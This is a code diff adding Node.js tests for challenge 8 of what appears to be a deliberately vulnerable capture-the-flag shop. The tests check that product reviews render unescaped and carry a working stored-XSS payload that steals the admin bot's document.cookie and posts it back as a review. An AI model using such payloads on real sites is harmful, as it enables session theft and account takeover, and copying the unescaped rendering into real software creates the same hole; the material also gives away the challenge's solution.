@@ -4,6 +4,7 @@ const { test, before, after } = require('node:test');
 const assert = require('node:assert/strict');
 const { startShop } = require('../helpers/server');
 const { Client } = require('../helpers/client');
+const { startBot } = require('../../bot/admin-bot');
 const flag = require('../../config/flags');
 
 let shop;
@@ -31,4 +32,34 @@ test('7: a normal search still lists matching products and leaks no flag', async
   const html = await search('mug');
   assert.match(html, /Coffee Mug/);
   assert.doesNotMatch(html, /CMCTF\{/);
+});
+
+// Challenge 8 - Poisoned Review (stored XSS, the admin bot reads new reviews)
+test('8: a stored review is rendered without HTML escaping', async () => {
+  const c = new Client(shop.url);
+  await c.login('alice', 'alice2026!');
+  const payload = '<script>document.title="xss"</script>';
+  await c.post('/products/2/reviews', { rating: '5', comment: payload });
+  const page = (await c.get('/products/2')).text;
+  assert.ok(page.includes(payload), 'the stored comment should be rendered verbatim, not escaped');
+});
+
+test('8: a stored review runs in the admin bot and steals its cookie (flag 8)', async () => {
+  const bot = startBot({ baseUrl: shop.url, intervalMs: 10000000 });
+  await new Promise((r) => setTimeout(r, 300)); // let the first pass (login + seeded reviews) finish
+
+  // The attacker plants a review whose script sends the admin's cookie back as a new review.
+  const attacker = new Client(shop.url);
+  await attacker.login('bob', 'B0b-the-builder');
+  const payload = "<script>fetch('/products/4/reviews',{method:'POST',"
+    + "headers:{'Content-Type':'application/x-www-form-urlencoded'},"
+    + "body:'rating=5&comment='+encodeURIComponent(document.cookie)})</script>";
+  await attacker.post('/products/4/reviews', { rating: '5', comment: payload });
+
+  await bot.tick(); // the admin reads the new review; the script runs in its session
+  await new Promise((r) => setTimeout(r, 500)); // let the exfiltration request complete
+  bot.stop();
+
+  const page = (await new Client(shop.url).get('/products/4')).text;
+  assert.ok(page.includes(flag(8)), 'the admin cookie (flag 8) should be stolen and posted back');
 });
